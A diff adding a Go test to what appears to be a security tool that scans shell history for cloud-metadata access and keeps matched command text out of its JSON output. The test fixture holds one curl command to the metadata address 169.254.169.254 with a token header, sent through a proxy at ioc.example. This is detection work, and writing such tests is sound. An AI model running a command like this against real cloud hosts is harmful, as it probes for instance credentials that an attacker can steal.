@@ -109,3 +109,38 @@ func TestCloudMetadataCommandHistory(t *testing.T) {
 		t.Fatalf("empty input generated findings: %v", got)
 	}
 }
+
+func TestCloudMetadataHistoryMatchesHiddenText(t *testing.T) {
+	path := filepath.Join(t.TempDir(), ".bash_history")
+	history := "ApprovedProbe curl -H 'X-Token: SyntheticNeverReported' http://169.254.169.254/ --proxy http://ioc.example:80\n" +
+		"curl http://other.example/\n"
+	if err := os.WriteFile(path, []byte(history), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	items := collectCmdHistory([]string{path})
+	if len(items) != 2 {
+		t.Fatalf("expected two command findings, got %d", len(items))
+	}
+	for _, indicator := range []string{"approvedprobe", "IOC.example", "169.254.169.254", "SyntheticNeverReported"} {
+		if !items[0].HiddenCommandContains(indicator) {
+			t.Fatal("missing match against hidden metadata command")
+		}
+	}
+	for _, indicator := range []string{"", "no-match"} {
+		if items[0].HiddenCommandContains(indicator) {
+			t.Fatal("unexpected match against hidden metadata command")
+		}
+	}
+	if items[1].HiddenCommandContains("other.example") {
+		t.Fatal("non-metadata command should not store a hidden copy")
+	}
+	data, err := json.Marshal(items)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, hidden := range []string{"ApprovedProbe", "ioc.example", "SyntheticNeverReported"} {
+		if strings.Contains(strings.ToLower(string(data)), strings.ToLower(hidden)) {
+			t.Fatal("hidden command text leaked into JSON")
+		}
+	}
+}
